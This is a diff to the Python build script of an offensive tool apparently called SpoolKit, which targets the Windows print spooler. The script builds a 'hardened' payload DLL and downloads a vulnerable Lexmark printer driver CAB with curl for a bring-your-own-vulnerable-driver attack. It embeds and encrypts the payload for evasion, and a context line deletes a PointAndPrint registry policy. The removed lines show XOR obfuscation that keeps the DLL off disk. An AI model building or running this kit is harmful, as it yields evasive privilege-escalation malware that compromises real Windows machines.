@@ -37,35 +37,20 @@ reg delete "HKLM\Software\Policies\Microsoft\Windows NT\Printers\PointAndPrint" 
 
 
 def compile():
-    payload_dll = os.path.join(HERE, 'payload', 'payload.dll')
-    payload_cs = os.path.join(HERE, 'Payload.cs')
     drivers_dir = os.path.join(HERE, 'drivers')
     lexmark_cab = os.path.join(drivers_dir, 'LMUD1o40.cab')
     # 1. build the hardened payload DLL (string transform + MinGW + .dat2 encryption)
     import payload_build
     payload_build.build()
-    # 2. embed it as a C# byte array, XOR-obfuscated (evasion: no plaintext DLL on disk)
-    data = open(payload_dll, 'rb').read()
-    key = 0x3C
-    enc = bytes(b ^ key for b in data)
-    lines = [','.join(str(b) for b in enc[i:i + 24]) for i in range(0, len(enc), 24)]
-    with open(payload_cs, 'w') as f:
-        f.write("// Auto-generated: embedded SpoolKit payload DLL (payload.dll), XOR-obfuscated.\n")
-        f.write("static class Payload\n{\n    static readonly byte[] Enc = new byte[]\n    {\n")
-        f.write(",\n".join('        ' + l for l in lines))
-        f.write("\n    };\n")
-        f.write(f"    const byte Key = 0x{key:02X};\n")
-        f.write("    public static byte[] Dll\n    {\n        get\n        {\n            var r = new byte[Enc.Length];\n            for (int i = 0; i < Enc.Length; i++) r[i] = (byte)(Enc[i] ^ Key);\n            return r;\n        }\n    }\n}\n")
-    # 3. fetch the Lexmark driver CAB (embedded as a resource for airgapped BYOVD)
+    # 2. fetch the Lexmark driver CAB (embedded as a resource, XOR-encrypted)
     if not os.path.exists(lexmark_cab):
         os.makedirs(drivers_dir, exist_ok=True)
         url = 'https://github.com/jacob-baines/concealed_position/raw/main/cab_files/ACIDDAMAGE/LMUD1o40.cab'
         print(f'downloading {url} ...')
         subprocess.run(['curl', '-sL', '-o', lexmark_cab, url], check=True)
-    # 4. compile the C# tool (embed the CAB as a managed resource)
-    subprocess.run(['mcs', '-out:' + EXE, '-r:System.ServiceProcess.dll',
-                    '-resource:' + lexmark_cab + ',LexmarkCab.cab', SRC, payload_cs, 'Drivers.cs'], check=True)
-    print(f'compiled {EXE} ({os.path.getsize(EXE)} bytes, payload {len(data)} bytes, XOR key 0x{key:02X})')
+    # 3. obfuscate SpoolKit.cs, encrypt the CAB, embed the payload, compile with mcs
+    payload_build.build_csharp(cab=lexmark_cab, mcs='mcs', out=EXE)
+    print(f'compiled {EXE} ({os.path.getsize(EXE)} bytes)')
 
 
 def serve():
